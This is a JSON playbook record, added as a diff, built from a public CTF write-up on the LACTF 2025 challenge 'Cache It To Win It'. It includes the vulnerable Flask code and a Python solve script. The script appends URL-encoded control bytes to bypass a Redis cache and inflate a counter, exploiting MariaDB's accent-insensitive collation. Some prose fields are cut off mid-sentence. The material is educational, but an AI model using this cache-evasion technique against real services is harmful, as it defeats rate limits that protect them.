@@ -1,0 +1,237 @@
+{
+  "id": "cuctf-ctf-writeups-8ea1d4210612",
+  "technique_id": "TECH-69F2F4285F841387",
+  "name": "Cache It To Win It",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "general",
+  "platform": "Lactf 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https",
+    "redis",
+    "docker"
+  ],
+  "technologies": [
+    "MariaDB",
+    "Python",
+    "Flask",
+    "Redis",
+    "Docker"
+  ],
+  "description": "This challenge uses URL byte encodings to avoid a simple REDIS cache, allowing the attacker to execute the python code related to a path more often than intended. Artifacts: app.py: vulnerable Flask server defined in a python file docker-compose.yaml: Docker compose file to spin up the Redis cache, MariaDB SQL database, and Flask server, and set up environment variables such as the flag. Dockerfile: the Dockerfile defining the Flask server environment. init.sql: initial SQL to create the necessary tables in the database. requirements.txt: Python requirements file solve.py: Python script to solve the challenge test.py: Python scripts to test python utf-8 implementation.",
+  "concept": "When an SQL server interprets strings, it will use a collation type, which essentially defines how it decides if two strings are equal, and how to sort them if not. There are normally rules related to how it handles capital letters, whitespace, both generally and trailing, and the full utf character set with accents and the like. By default, this mariaDB database uses the utf8mb4_uca1400_ai_ci collation. This collation is case insensitive (ci) and accent insensitive (ai). The normalize_uuid function does capitalize every letter before saving in the cache, so we will not be able to just capitalize a letter to solve this, but it has no way to deal with accents. By default, python will both dea",
+  "objective": "Reproduce the documented solution for Cache It To Win It and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Context",
+    "Vulnerability",
+    "Exploitation",
+    "Exploitation (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "CUCTF/ctf-writeups",
+    "url": "https://github.com/CUCTF/ctf-writeups/blob/735ab9bae56924b6ef14323a8f57b96076d0c19c/lactf-2025/web/cache-it-to-win-it/cache-it-to-win-it.md",
+    "author": "CUCTF",
+    "license": "not stated",
+    "path": "lactf-2025/web/cache-it-to-win-it/cache-it-to-win-it.md",
+    "commit": "735ab9bae56924b6ef14323a8f57b96076d0c19c",
+    "retrieved_at": "2026-11-25T16:42:00.419461+00:00",
+    "content_sha256": "3ea520278db88d0fb96c83b428fc58d046ff7065a867bbf51fd70773cbfadc23",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e8d1d01fab40dd64e989e65ef65a55bca052541cd9be1af001650efe8a1dc53e",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/CUCTF/ctf-writeups/blob/735ab9bae56924b6ef14323a8f57b96076d0c19c/lactf-2025/web/cache-it-to-win-it/cache-it-to-win-it.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CUCTF/ctf-writeups/blob/735ab9bae56924b6ef14323a8f57b96076d0c19c/lactf-2025/web/cache-it-to-win-it/cache-it-to-win-it.md"
+  ],
+  "source_repository": "CUCTF/ctf-writeups",
+  "author": "CUCTF",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:42:00.419511+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Cache It To Win It",
+      "general",
+      "Lactf 2025"
+    ],
+    "services": [
+      "http",
+      "https",
+      "redis",
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "context",
+      "phase": "analysis",
+      "title": "Context",
+      "action": "The Cache It To Win It challenge authors provide a website that serves as the challenge. They also provide a copy of the server source code, in the form of a Python file (app.py). The server is a simple Flask server, which contains backend logic and serves the user a barebones frontend. The site has very little user input, just assigning the user a unique user ID, then allowing them to check if they \"won.\" When the user clicks the link to check if they are a winner, they are directed to this pag",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def normalize_uuid(uuid: str):\n    uuid_l = list(uuid)\n    i = 0\n    for i in range(len(uuid)):\n        uuid_l[i] = uuid_l[i].upper()\n        if uuid_l[i] == \"-\":\n            uuid_l.pop(i)\n            uuid_l.append(\" \")\n\n    return \"\".join(uuid_l)\n\ndef make_cache_key():\n    return f\"GET_check_uuids:{normalize_uuid(request.args.get('uuid'))}\"[:64]  # prevent spammers from filling redis cache\n\ncheck_bp = Blueprint(\"check_bp\", __name__)\n\n@check_bp.route(\"/check\")\n@cache.cached(timeout=604800, make_cache_key=make_cache_key)\ndef check():\n    user_uuid = request.args.get(\"uuid\")\n    if not user_uuid:\n        return {\"error\": \"UUID parameter is required\"}, 400\n\n    run_query(\"UPDATE users SET value = value + 1 WHERE id = %s;\", (user_uuid,))\n    res = run_query(\"SELECT * FROM users WHERE id = %s;\", (user_uuid,))\n    g.cache_hit = False\n    if \"affected_rows\" not in res:\n        print(\"ERRROR:\", res)\n        return \"Error\"\n    if res[\"affected_rows\"] == 0:\n        return \"Invalid account ID\"\n    num_wins = res[\"result\"][0][\"value\"]\n    if num_wins >= 100:\n        return f\"\"\"CONGRATS! YOU HAVE WON.............. A FLAG! {os.getenv(\"FLAG\")}\"\"\"\n    return f\"\"\"Congrats! You have won! Only {100 - res[\"result\"][0][\"value\"]} more wins to go.\n    Next attempt allowed at: {(datetime.datetime.now() + datetime.timedelta(days=7)).isoformat(sep=\" \")} UTCGo back to the homepage\"\"\"",
+      "language": "python",
+      "tool": "",
+      "expected": "Returning via the link and and checking again if you won does not decrement the counter, instead you get a cache hit in the response headers.",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "When an SQL server interprets strings, it will use a collation type, which essentially defines how it decides if two strings are equal, and how to sort them if not. There are normally rules related to how it handles capital letters, whitespace, both generally and trailing, and the full utf character set with accents and the like. By default, this mariaDB database uses the utf8mb4_uca1400_ai_ci collation. This collation is case insensitive (ci) and accent insensitive (ai). The normalize_uuid func\n\nDocumented artifact:\nb'Caf\\xc3\\xa9' normalized is b'CAF\\xc3\\x89'\nb'cafe\\xcc\\x81' normalized is b'CAFE\\xcc\\x81'\nb'cafe\\x01' normalized is b'CAFE\\x01'\nb'cafe\\x00' normalized is b'CAFE\\x00'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Exploit overview: The exploit uses the fact that the collation can map several different strings to the same value for purposes of the SQL database. Input restrictions: We are sending strings over the web, so we have to url-encode them. Additionally, the make_cache_key function limits the length of the string to 64 bytes, so any changes beyond 64 bytes will not be seen by the cache. Exploit Description: Dealing with which ascii chars make valid accents is a bit of a pain, and there is little in\n\nDocumented artifact:\nhttps://cache-it-to-win-it.chall.lac.tf/check?uuid=a23d3e4b-bde2-4211-bf53-df0ddc42d301%01\n\nCongrats! You have won! Only 98 more wins to go.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "Exploit overview: The exploit uses the fact that the collation can map several different strings to the same value for purposes of the SQL database. Input restrictions: We are sending strings over the web, so we have to url-encode them. Additionally, the make_cache_key function limits the length of the string to 64 bytes, so any changes beyond 64 bytes will not be seen by the cache. Exploit Description: Dealing with which ascii chars make valid accents is a bit of a pain, and there is little in",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nfrom bs4 import BeautifulSoup\nserver = \"https://cache-it-to-win-it.chall.lac.tf/\"\nresponse = requests.get(server)\nsoup = BeautifulSoup(response.text, 'html.parser')\n# getting the uuid string\nuuid_str = soup.title.string\nresponse = requests.get(server + \"check?uuid=\" + uuid_str)\nadd = \"\"\ncounter = 0\nprint(\"uuid:\", uuid_str)\n#iterating through nonprintable chars. We have to use 2 so the total gets to 100.\nwhile \"FLAG\" not in response.text:\n    add = \"%\" + hex(counter % 31)[2:].zfill(2) + \"%\" + hex(counter // 31)[2:].zfill(2)\n    response = requests.get(server + \"check?uuid=\" + uuid_str + add)\n    counter += 1\nprint(response.text)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "context",
+      "phase": "analysis",
+      "title": "Context",
+      "action": "The Cache It To Win It challenge authors provide a website that serves as the challenge. They also provide a copy of the server source code, in the form of a Python file (app.py). The server is a simple Flask server, which contains backend logic and serves the user a barebones frontend. The site has very little user input, just assigning the user a unique user ID, then allowing them to check if they \"won.\" When the user clicks the link to check if they are a winner, they are directed to this pag",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def normalize_uuid(uuid: str):\n    uuid_l = list(uuid)\n    i = 0\n    for i in range(len(uuid)):\n        uuid_l[i] = uuid_l[i].upper()\n        if uuid_l[i] == \"-\":\n            uuid_l.pop(i)\n            uuid_l.append(\" \")\n\n    return \"\".join(uuid_l)\n\ndef make_cache_key():\n    return f\"GET_check_uuids:{normalize_uuid(request.args.get('uuid'))}\"[:64]  # prevent spammers from filling redis cache\n\ncheck_bp = Blueprint(\"check_bp\", __name__)\n\n@check_bp.route(\"/check\")\n@cache.cached(timeout=604800, make_cache_key=make_cache_key)\ndef check():\n    user_uuid = request.args.get(\"uuid\")\n    if not user_uuid:\n        return {\"error\": \"UUID parameter is required\"}, 400\n\n    run_query(\"UPDATE users SET value = value + 1 WHERE id = %s;\", (user_uuid,))\n    res = run_query(\"SELECT * FROM users WHERE id = %s;\", (user_uuid,))\n    g.cache_hit = False\n    if \"affected_rows\" not in res:\n        print(\"ERRROR:\", res)\n        return \"Error\"\n    if res[\"affected_rows\"] == 0:\n        return \"Invalid account ID\"\n    num_wins = res[\"result\"][0][\"value\"]\n    if num_wins >= 100:\n        return f\"\"\"CONGRATS! YOU HAVE WON.............. A FLAG! {os.getenv(\"FLAG\")}\"\"\"\n    return f\"\"\"Congrats! You have won! Only {100 - res[\"result\"][0][\"value\"]} more wins to go.\n    Next attempt allowed at: {(datetime.datetime.now() + datetime.timedelta(days=7)).isoformat(sep=\" \")} UTCGo back to the homepage\"\"\"",
+      "language": "python",
+      "tool": "",
+      "expected": "Returning via the link and and checking again if you won does not decrement the counter, instead you get a cache hit in the response headers.",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "When an SQL server interprets strings, it will use a collation type, which essentially defines how it decides if two strings are equal, and how to sort them if not. There are normally rules related to how it handles capital letters, whitespace, both generally and trailing, and the full utf character set with accents and the like. By default, this mariaDB database uses the utf8mb4_uca1400_ai_ci collation. This collation is case insensitive (ci) and accent insensitive (ai). The normalize_uuid func\n\nDocumented artifact:\nb'Caf\\xc3\\xa9' normalized is b'CAF\\xc3\\x89'\nb'cafe\\xcc\\x81' normalized is b'CAFE\\xcc\\x81'\nb'cafe\\x01' normalized is b'CAFE\\x01'\nb'cafe\\x00' normalized is b'CAFE\\x00'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Exploit overview: The exploit uses the fact that the collation can map several different strings to the same value for purposes of the SQL database. Input restrictions: We are sending strings over the web, so we have to url-encode them. Additionally, the make_cache_key function limits the length of the string to 64 bytes, so any changes beyond 64 bytes will not be seen by the cache. Exploit Description: Dealing with which ascii chars make valid accents is a bit of a pain, and there is little in\n\nDocumented artifact:\nhttps://cache-it-to-win-it.chall.lac.tf/check?uuid=a23d3e4b-bde2-4211-bf53-df0ddc42d301%01\n\nCongrats! You have won! Only 98 more wins to go.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "Exploit overview: The exploit uses the fact that the collation can map several different strings to the same value for purposes of the SQL database. Input restrictions: We are sending strings over the web, so we have to url-encode them. Additionally, the make_cache_key function limits the length of the string to 64 bytes, so any changes beyond 64 bytes will not be seen by the cache. Exploit Description: Dealing with which ascii chars make valid accents is a bit of a pain, and there is little in",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nfrom bs4 import BeautifulSoup\nserver = \"https://cache-it-to-win-it.chall.lac.tf/\"\nresponse = requests.get(server)\nsoup = BeautifulSoup(response.text, 'html.parser')\n# getting the uuid string\nuuid_str = soup.title.string\nresponse = requests.get(server + \"check?uuid=\" + uuid_str)\nadd = \"\"\ncounter = 0\nprint(\"uuid:\", uuid_str)\n#iterating through nonprintable chars. We have to use 2 so the total gets to 100.\nwhile \"FLAG\" not in response.text:\n    add = \"%\" + hex(counter % 31)[2:].zfill(2) + \"%\" + hex(counter // 31)[2:].zfill(2)\n    response = requests.get(server + \"check?uuid=\" + uuid_str + add)\n    counter += 1\nprint(response.text)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "strings",
+    "file",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:42:00.610329+00:00",
+  "updated_at": "2026-11-25T16:42:00.610347+00:00"
+}
